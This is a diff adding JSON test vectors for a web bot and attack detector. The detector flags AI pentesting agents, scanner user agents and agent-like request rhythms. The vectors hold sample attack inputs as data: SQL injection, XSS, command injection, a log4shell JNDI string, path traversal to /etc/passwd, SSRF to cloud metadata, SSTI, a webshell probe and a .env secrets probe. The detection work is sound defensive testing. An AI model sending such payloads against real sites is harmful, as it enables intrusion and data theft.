@@ -1,0 +1,1067 @@
+{
+  "ua_samples": {
+    "aws": "aws-cli/2.17.0 Python/3.11.9 Linux/6.8.0 botocore/2.0.0",
+    "browser": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36",
+    "curl": "curl/8.5.0",
+    "headless": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/121.0.0.0 Safari/537.36",
+    "python": "python-requests/2.32.3"
+  },
+  "vectors": [
+    {
+      "expect": [],
+      "framework": false,
+      "name": "plain browser page view",
+      "request": {
+        "headers": [
+          "accept",
+          "accept-language",
+          "user-agent",
+          "sec-ch-ua"
+        ],
+        "path": "/blog/first-post/",
+        "user_agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      }
+    },
+    {
+      "expect": [],
+      "framework": true,
+      "name": "next.js app router prefetch is framework traffic",
+      "request": {
+        "headers": [
+          "accept",
+          "rsc",
+          "next-router-prefetch",
+          "next-router-state-tree",
+          "user-agent"
+        ],
+        "path": "/categories/gaming",
+        "query": "_rsc=1x9ab",
+        "user_agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      }
+    },
+    {
+      "expect": [],
+      "framework": true,
+      "name": "next.js image optimiser is framework traffic",
+      "request": {
+        "path": "/_next/image",
+        "query": "url=%2Fimg%2Fhero.png&w=1080&q=75",
+        "user_agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      }
+    },
+    {
+      "expect": [],
+      "framework": false,
+      "name": "a param merely containing _rsc is not framework traffic",
+      "request": {
+        "path": "/search",
+        "query": "q=_rsc&my_rsc=1",
+        "user_agent": "curl/8.5.0"
+      }
+    },
+    {
+      "expect": [],
+      "name": "search query with sql-ish words is not sqli",
+      "request": {
+        "path": "/search",
+        "query": "q=union+square+and+select+citizens&page=2&id=5",
+        "user_agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0 Safari/605.1.15"
+      }
+    },
+    {
+      "expect": [],
+      "name": "ampersand id param is not command injection",
+      "request": {
+        "path": "/api/items",
+        "query": "sort=asc&id=42&whoami=me",
+        "user_agent": "curl/8.5.0"
+      }
+    },
+    {
+      "expect": [],
+      "name": "googlebot",
+      "request": {
+        "path": "/robots.txt",
+        "user_agent": "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)"
+      }
+    },
+    {
+      "expect": [
+        "hexstrike.http_ua"
+      ],
+      "name": "hexstrike http tool",
+      "request": {
+        "path": "/login",
+        "user_agent": "HexStrike-HTTP-Framework/1.0 (Advanced Security Testing)"
+      }
+    },
+    {
+      "expect": [
+        "hexstrike.browser_ua"
+      ],
+      "name": "hexstrike browser agent",
+      "request": {
+        "path": "/",
+        "user_agent": "HexStrike-BrowserAgent/1.0 (Security Testing)"
+      }
+    },
+    {
+      "expect": [
+        "hexstrike.fork_ua"
+      ],
+      "name": "hexstrike fork ua",
+      "request": {
+        "path": "/",
+        "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) HexStrike/7.0"
+      }
+    },
+    {
+      "expect": [
+        "hexstrike.exploit_ua"
+      ],
+      "name": "hexstrike generated exploit",
+      "request": {
+        "path": "/cgi-bin/test",
+        "user_agent": "Mozilla/5.0 (Compatible Exploit)"
+      }
+    },
+    {
+      "expect": [
+        "hexstrike.xss_marker"
+      ],
+      "name": "hexstrike xss marker, url-encoded, in query",
+      "request": {
+        "path": "/search",
+        "query": "q=%3ChexstrikeXSSTest123%3E",
+        "user_agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      }
+    },
+    {
+      "expect": [
+        "cyberstrikeai.webshell_ua",
+        "cyberstrikeai.ua",
+        "cyberstrikeai.osprobe"
+      ],
+      "name": "cyberstrikeai webshell manager",
+      "request": {
+        "body": "pass=x&cmd=echo+%3AOSPROBE_%25OS%25%3AEND",
+        "method": "POST",
+        "path": "/uploads/shell.php",
+        "user_agent": "Mozilla/5.0 (compatible; CyberStrikeAI-WebShell/1.0)"
+      }
+    },
+    {
+      "expect": [
+        "cyberstrikeai.ua"
+      ],
+      "name": "cyberstrikeai fork ua",
+      "request": {
+        "path": "/",
+        "user_agent": "CyberStrikeAI/1.7.11"
+      }
+    },
+    {
+      "expect": [
+        "artex.spa_api_recon_ua"
+      ],
+      "name": "artex spa api recon spider",
+      "request": {
+        "path": "/static/js/main.4f2a.js",
+        "user_agent": "Mozilla/5.0 (spa-api-recon spider)"
+      }
+    },
+    {
+      "expect": [
+        "artex.marker_ua"
+      ],
+      "name": "artex enrich (disputed string)",
+      "request": {
+        "path": "/",
+        "user_agent": "artex-enrich/1.0"
+      }
+    },
+    {
+      "expect": [
+        "artex.key_header"
+      ],
+      "name": "artex key header",
+      "request": {
+        "headers": [
+          "user-agent",
+          "accept",
+          "X-ARTX-KEY"
+        ],
+        "path": "/api/v1/me",
+        "user_agent": "curl/7.88.1"
+      }
+    },
+    {
+      "expect": [
+        "artex.norma_ua"
+      ],
+      "name": "norma web fetch",
+      "request": {
+        "path": "/about",
+        "user_agent": "norma/0.4"
+      }
+    },
+    {
+      "expect": [
+        "pentagi.ua"
+      ],
+      "name": "pentagi search ua",
+      "request": {
+        "path": "/",
+        "user_agent": "PentAGI/1.0"
+      }
+    },
+    {
+      "expect": [
+        "scanner.sqlmap_ua",
+        "payload.sqli"
+      ],
+      "name": "sqlmap default ua with payload",
+      "request": {
+        "path": "/item.php",
+        "query": "id=1%27%20UNION%20ALL%20SELECT%20NULL%2CNULL--%20-",
+        "user_agent": "sqlmap/1.8.4#stable (https://sqlmap.org)"
+      }
+    },
+    {
+      "expect": [
+        "scanner.nmap_nse_ua"
+      ],
+      "name": "nmap nse",
+      "request": {
+        "path": "/nmaplowercheck1733",
+        "user_agent": "Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)"
+      }
+    },
+    {
+      "expect": [
+        "scanner.ffuf_ua"
+      ],
+      "name": "ffuf",
+      "request": {
+        "path": "/admin",
+        "user_agent": "Fuzz Faster U Fool v2.1.0-dev"
+      }
+    },
+    {
+      "expect": [
+        "scanner.gobuster_ua"
+      ],
+      "name": "gobuster",
+      "request": {
+        "path": "/backup",
+        "user_agent": "gobuster/3.6"
+      }
+    },
+    {
+      "expect": [
+        "probe.secrets_files"
+      ],
+      "name": "env probe",
+      "request": {
+        "path": "/.env",
+        "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+      }
+    },
+    {
+      "expect": [
+        "scanner.headless_ua"
+      ],
+      "name": "headless chrome page",
+      "request": {
+        "path": "/",
+        "user_agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/121.0.0.0 Safari/537.36"
+      }
+    },
+    {
+      "expect": [
+        "payload.oast_callback"
+      ],
+      "name": "interactsh callback in param",
+      "request": {
+        "path": "/fetch",
+        "query": "url=http://c2v1abcd.oast.fun/x",
+        "user_agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/87.0.4280.88 Safari/537.36"
+      }
+    },
+    {
+      "expect": [
+        "payload.traversal"
+      ],
+      "name": "double-encoded traversal",
+      "request": {
+        "path": "/download",
+        "query": "file=%252e%252e%252f%252e%252e%252fetc%252fpasswd",
+        "user_agent": "python-requests/2.32.3"
+      }
+    },
+    {
+      "expect": [
+        "payload.ssti",
+        "payload.ssrf_metadata"
+      ],
+      "name": "ssrf to metadata plus ssti",
+      "request": {
+        "path": "/preview",
+        "query": "u=http://169.254.169.254/latest/meta-data/&t={{7*7}}",
+        "user_agent": "python-requests/2.32.3"
+      }
+    },
+    {
+      "expect": [
+        "payload.xss"
+      ],
+      "name": "xss in query",
+      "request": {
+        "path": "/search",
+        "query": "q=%3Cscript%3Ealert(document.domain)%3C/script%3E",
+        "user_agent": "curl/8.5.0"
+      }
+    },
+    {
+      "expect": [
+        "payload.cmdi"
+      ],
+      "name": "command injection",
+      "request": {
+        "path": "/ping",
+        "query": "host=127.0.0.1;id",
+        "user_agent": "curl/8.5.0"
+      }
+    },
+    {
+      "expect": [
+        "payload.jndi"
+      ],
+      "name": "log4shell",
+      "request": {
+        "path": "/",
+        "query": "x=${jndi:ldap://a.b/c}",
+        "user_agent": "curl/8.5.0"
+      }
+    },
+    {
+      "expect": [
+        "recon.api_spec"
+      ],
+      "name": "openapi spec fetch",
+      "request": {
+        "path": "/openapi.json",
+        "user_agent": "python-requests/2.32.3"
+      }
+    },
+    {
+      "fired": [],
+      "level": "none",
+      "name": "human reading three pages does not look like an agent",
+      "not_fired": [
+        "behavior.burst_pause",
+        "behavior.ua_family_mix",
+        "behavior.not_found_spray",
+        "behavior.path_spray"
+      ],
+      "sequence": [
+        {
+          "path": "/",
+          "status": 200,
+          "t": 0,
+          "ua": "browser"
+        },
+        {
+          "path": "/assets/site.css",
+          "status": 200,
+          "t": 0.2,
+          "ua": "browser"
+        },
+        {
+          "path": "/assets/app.js",
+          "status": 200,
+          "t": 0.3,
+          "ua": "browser"
+        },
+        {
+          "path": "/img/logo.svg",
+          "status": 200,
+          "t": 0.4,
+          "ua": "browser"
+        },
+        {
+          "path": "/blog/",
+          "status": 200,
+          "t": 40,
+          "ua": "browser"
+        },
+        {
+          "path": "/assets/site.css",
+          "status": 304,
+          "t": 40.2,
+          "ua": "browser"
+        },
+        {
+          "path": "/img/cover.webp",
+          "status": 200,
+          "t": 41,
+          "ua": "browser"
+        },
+        {
+          "path": "/blog/post-1/",
+          "status": 200,
+          "t": 95,
+          "ua": "browser"
+        },
+        {
+          "path": "/img/post-1.webp",
+          "status": 200,
+          "t": 95.3,
+          "ua": "browser"
+        },
+        {
+          "path": "/favicon.ico",
+          "status": 200,
+          "t": 300,
+          "ua": "browser"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "behavior.ua_family_mix",
+        "behavior.not_found_spray"
+      ],
+      "name": "artex-style ua mixing in one minute",
+      "not_fired": [
+        "behavior.burst_pause"
+      ],
+      "sequence": [
+        {
+          "every": 2,
+          "path": "/api/v1/r{i}",
+          "repeat": 6,
+          "status": 404,
+          "t": 0,
+          "ua": "curl"
+        },
+        {
+          "every": 2,
+          "path": "/api/v2/r{i}",
+          "repeat": 6,
+          "status": 404,
+          "t": 12,
+          "ua": "python"
+        },
+        {
+          "every": 2,
+          "path": "/admin/r{i}",
+          "repeat": 6,
+          "status": 403,
+          "t": 24,
+          "ua": "browser"
+        },
+        {
+          "every": 2,
+          "path": "/s3/r{i}",
+          "repeat": 4,
+          "status": 404,
+          "t": 36,
+          "ua": "aws"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "behavior.burst_pause",
+        "behavior.not_found_spray"
+      ],
+      "name": "agent bursts separated by model thinking time",
+      "sequence": [
+        {
+          "every": 0.5,
+          "path": "/a{i}",
+          "repeat": 5,
+          "status": 404,
+          "t": 0,
+          "ua": "python"
+        },
+        {
+          "every": 0.5,
+          "path": "/b{i}",
+          "repeat": 5,
+          "status": 404,
+          "t": 12,
+          "ua": "python"
+        },
+        {
+          "every": 0.5,
+          "path": "/c{i}",
+          "repeat": 5,
+          "status": 200,
+          "t": 30,
+          "ua": "python"
+        },
+        {
+          "every": 0.5,
+          "path": "/d{i}",
+          "repeat": 5,
+          "status": 404,
+          "t": 41,
+          "ua": "python"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "behavior.spec_then_spray"
+      ],
+      "name": "spec then spray",
+      "sequence": [
+        {
+          "path": "/openapi.json",
+          "status": 200,
+          "t": 0,
+          "ua": "python"
+        },
+        {
+          "every": 3,
+          "path": "/api/v1/endpoint{i}",
+          "repeat": 22,
+          "status": 401,
+          "t": 5,
+          "ua": "python"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "behavior.probe_until_ok"
+      ],
+      "name": "probe until ok",
+      "sequence": [
+        {
+          "path": "/api/login",
+          "status": 400,
+          "t": 0,
+          "ua": "curl"
+        },
+        {
+          "path": "/api/login",
+          "status": 422,
+          "t": 10,
+          "ua": "curl"
+        },
+        {
+          "path": "/api/login",
+          "status": 401,
+          "t": 20,
+          "ua": "curl"
+        },
+        {
+          "path": "/api/login",
+          "status": 200,
+          "t": 30,
+          "ua": "curl"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "payload.sqli",
+        "payload.xss",
+        "payload.traversal",
+        "payload.ssti",
+        "behavior.multi_attack_classes"
+      ],
+      "level": "block",
+      "name": "many attack classes in one session",
+      "sequence": [
+        {
+          "path": "/s",
+          "query": "q=1%27%20or%201%3D1",
+          "status": 200,
+          "t": 0,
+          "ua": "python"
+        },
+        {
+          "path": "/s",
+          "query": "q=%3Cscript%3Ealert(1)%3C/script%3E",
+          "status": 200,
+          "t": 20,
+          "ua": "python"
+        },
+        {
+          "path": "/f",
+          "query": "p=../../../etc/passwd",
+          "status": 404,
+          "t": 40,
+          "ua": "python"
+        },
+        {
+          "path": "/t",
+          "query": "n={{7*7}}",
+          "status": 200,
+          "t": 60,
+          "ua": "python"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "behavior.pentagi_double_fetch",
+        "scanner.headless_ua"
+      ],
+      "name": "pentagi double fetch",
+      "sequence": [
+        {
+          "path": "/pricing",
+          "status": 200,
+          "t": 0,
+          "ua": "headless"
+        },
+        {
+          "path": "/pricing",
+          "status": 200,
+          "t": 0.4,
+          "ua": "headless"
+        },
+        {
+          "path": "/favicon.ico",
+          "status": 200,
+          "t": 0.6,
+          "ua": "headless"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "behavior.hexstrike_browser_then_requests"
+      ],
+      "name": "hexstrike browser then python-requests",
+      "sequence": [
+        {
+          "path": "/account",
+          "status": 200,
+          "t": 0,
+          "ua": "browser"
+        },
+        {
+          "path": "/account",
+          "status": 200,
+          "t": 3,
+          "ua": "python"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "hexstrike.http_ua"
+      ],
+      "level": "block",
+      "name": "framework marker blocks on first request",
+      "sequence": [
+        {
+          "path": "/",
+          "status": 200,
+          "t": 0,
+          "ua": "HexStrike-HTTP-Framework/1.0 (Advanced Security Testing)"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "deception.html_comment_trap",
+        "deception.honeytoken"
+      ],
+      "level": "block",
+      "name": "html comment trap is high but honeytoken reuse blocks",
+      "sequence": [
+        {
+          "path": "/",
+          "status": 200,
+          "t": 0,
+          "ua": "curl"
+        },
+        {
+          "extra": [
+            "deception.html_comment_trap"
+          ],
+          "path": "/trap-path/",
+          "status": 200,
+          "t": 5,
+          "ua": "curl"
+        },
+        {
+          "extra": [
+            "deception.honeytoken"
+          ],
+          "path": "/api",
+          "status": 401,
+          "t": 10,
+          "ua": "curl"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "probe.secrets_files"
+      ],
+      "level": "none",
+      "name": "score decays and dedupes",
+      "sequence": [
+        {
+          "path": "/.env",
+          "status": 404,
+          "t": 0,
+          "ua": "browser"
+        },
+        {
+          "path": "/.env",
+          "status": 404,
+          "t": 1,
+          "ua": "browser"
+        },
+        {
+          "path": "/",
+          "status": 200,
+          "t": 86400,
+          "ua": "browser"
+        }
+      ]
+    },
+    {
+      "fired": [],
+      "level": "none",
+      "name": "lighthouse-style reloads of a next.js page are not an agent rhythm",
+      "not_fired": [
+        "behavior.burst_pause",
+        "behavior.path_spray"
+      ],
+      "sequence": [
+        {
+          "path": "/",
+          "status": 200,
+          "t": 0,
+          "ua": "browser"
+        },
+        {
+          "every": 0.2,
+          "headers": [
+            "rsc",
+            "next-router-prefetch"
+          ],
+          "path": "/categories/c{i}",
+          "query": "_rsc=ab12",
+          "repeat": 6,
+          "status": 200,
+          "t": 0.3,
+          "ua": "browser"
+        },
+        {
+          "every": 0.2,
+          "path": "/_next/image",
+          "query": "url=%2Fa.png&w=640&q=75",
+          "repeat": 2,
+          "status": 200,
+          "t": 1.6,
+          "ua": "browser"
+        },
+        {
+          "path": "/",
+          "status": 200,
+          "t": 12,
+          "ua": "browser"
+        },
+        {
+          "every": 0.2,
+          "headers": [
+            "rsc",
+            "next-router-prefetch"
+          ],
+          "path": "/categories/c{i}",
+          "query": "_rsc=ab12",
+          "repeat": 6,
+          "status": 200,
+          "t": 12.3,
+          "ua": "browser"
+        },
+        {
+          "path": "/",
+          "status": 200,
+          "t": 25,
+          "ua": "browser"
+        },
+        {
+          "every": 0.2,
+          "headers": [
+            "rsc",
+            "next-router-prefetch"
+          ],
+          "path": "/categories/c{i}",
+          "query": "_rsc=ab12",
+          "repeat": 6,
+          "status": 200,
+          "t": 25.3,
+          "ua": "browser"
+        },
+        {
+          "path": "/",
+          "status": 200,
+          "t": 38,
+          "ua": "browser"
+        },
+        {
+          "every": 0.2,
+          "headers": [
+            "rsc",
+            "next-router-prefetch"
+          ],
+          "path": "/categories/d{i}",
+          "query": "_rsc=ab12",
+          "repeat": 6,
+          "status": 200,
+          "t": 38.3,
+          "ua": "browser"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "behavior.burst_pause"
+      ],
+      "name": "the same rhythm without prefetch markers still counts",
+      "sequence": [
+        {
+          "every": 0.2,
+          "path": "/p{i}",
+          "repeat": 7,
+          "status": 200,
+          "t": 0,
+          "ua": "python"
+        },
+        {
+          "every": 0.2,
+          "path": "/q{i}",
+          "repeat": 7,
+          "status": 200,
+          "t": 12,
+          "ua": "python"
+        },
+        {
+          "every": 0.2,
+          "path": "/r{i}",
+          "repeat": 7,
+          "status": 200,
+          "t": 25,
+          "ua": "python"
+        },
+        {
+          "every": 0.2,
+          "path": "/s{i}",
+          "repeat": 7,
+          "status": 200,
+          "t": 38,
+          "ua": "python"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "recon.api_spec"
+      ],
+      "name": "reading a next.js site after an openapi probe is not a spray",
+      "not_fired": [
+        "behavior.spec_then_spray",
+        "behavior.path_spray"
+      ],
+      "sequence": [
+        {
+          "path": "/openapi.json",
+          "status": 404,
+          "t": 0,
+          "ua": "browser"
+        },
+        {
+          "every": 40,
+          "path": "/page{i}",
+          "repeat": 6,
+          "status": 200,
+          "t": 20,
+          "ua": "browser"
+        },
+        {
+          "every": 8,
+          "headers": [
+            "rsc",
+            "next-router-prefetch"
+          ],
+          "path": "/categories/x{i}",
+          "query": "_rsc=zz",
+          "repeat": 30,
+          "status": 200,
+          "t": 21,
+          "ua": "browser"
+        }
+      ]
+    },
+    {
+      "fired": [
+        "behavior.burst_pause",
+        "behavior.not_found_spray"
+      ],
+      "name": "spoofed prefetch headers do not hide a spray of guesses",
+      "sequence": [
+        {
+          "every": 0.5,
+          "headers": [
+            "rsc",
+            "next-router-prefetch"
+          ],
+          "path": "/admin{i}",
+          "repeat": 5,
+          "status": 404,
+          "t": 0,
+          "ua": "python"
+        },
+        {
+          "every": 0.5,
+          "headers": [
+            "rsc",
+            "next-router-prefetch"
+          ],
+          "path": "/backup{i}",
+          "repeat": 5,
+          "status": 404,
+          "t": 12,
+          "ua": "python"
+        },
+        {
+          "every": 0.5,
+          "headers": [
+            "rsc",
+            "next-router-prefetch"
+          ],
+          "path": "/api/v{i}",
+          "repeat": 5,
+          "status": 404,
+          "t": 30,
+          "ua": "python"
+        },
+        {
+          "every": 0.5,
+          "headers": [
+            "rsc",
+            "next-router-prefetch"
+          ],
+          "path": "/.git{i}",
+          "repeat": 5,
+          "status": 404,
+          "t": 41,
+          "ua": "python"
+        }
+      ]
+    },
+    {
+      "blocked": false,
+      "fired": [
+        "probe.admin_panels"
+      ],
+      "ip": "203.0.113.9",
+      "level": "suspect",
+      "name": "a wordpress probe every 94 minutes from an ordinary address stays suspect",
+      "sequence": [
+        {
+          "every": 5640,
+          "path": "/wp-admin/install.php",
+          "repeat": 40,
+          "status": 404,
+          "t": 0,
+          "ua": "http://site.example/wp-admin/install.php?step=1"
+        }
+      ]
+    },
+    {
+      "blocked": false,
+      "fired": [
+        "probe.admin_panels"
+      ],
+      "ip": "2a06:98c0:3600::103",
+      "level": "none",
+      "name": "the same probe from cloudflare workers does not add up but each request is refused",
+      "refuse_alone": true,
+      "sequence": [
+        {
+          "every": 5640,
+          "path": "/wp-admin/install.php",
+          "repeat": 40,
+          "status": 403,
+          "t": 0,
+          "ua": "http://site.example/wp-admin/install.php?step=1"
+        }
+      ]
+    },
+    {
+      "blocked": false,
+      "fired": [
+        "hexstrike.browser_ua",
+        "recon.api_spec"
+      ],
+      "ip": "2a06:98c0:3600::103",
+      "level": "none",
+      "name": "a framework marker from cloudflare workers does not block the clients behind it",
+      "refuse_alone": false,
+      "sequence": [
+        {
+          "path": "/",
+          "status": 403,
+          "t": 0,
+          "ua": "HexStrike-BrowserAgent/1.0 (Security Testing)"
+        },
+        {
+          "path": "/openapi.json",
+          "status": 200,
+          "t": 5,
+          "ua": "browser"
+        }
+      ]
+    },
+    {
+      "blocked": false,
+      "ip": "2a06:98c0:3600::103",
+      "level": "none",
+      "name": "behaviour rules do not mix the clients of a shared address",
+      "not_fired": [
+        "behavior.ua_family_mix",
+        "behavior.not_found_spray",
+        "behavior.path_spray"
+      ],
+      "sequence": [
+        {
+          "every": 1,
+          "path": "/nope{i}",
+          "repeat": 30,
+          "status": 404,
+          "t": 0,
+          "ua": "python"
+        },
+        {
+          "every": 1,
+          "path": "/none{i}",
+          "repeat": 30,
+          "status": 404,
+          "t": 31,
+          "ua": "curl"
+        },
+        {
+          "every": 1,
+          "path": "/x{i}",
+          "repeat": 5,
+          "status": 404,
+          "t": 62,
+          "ua": "browser"
+        }
+      ]
+    }
+  ]
+}
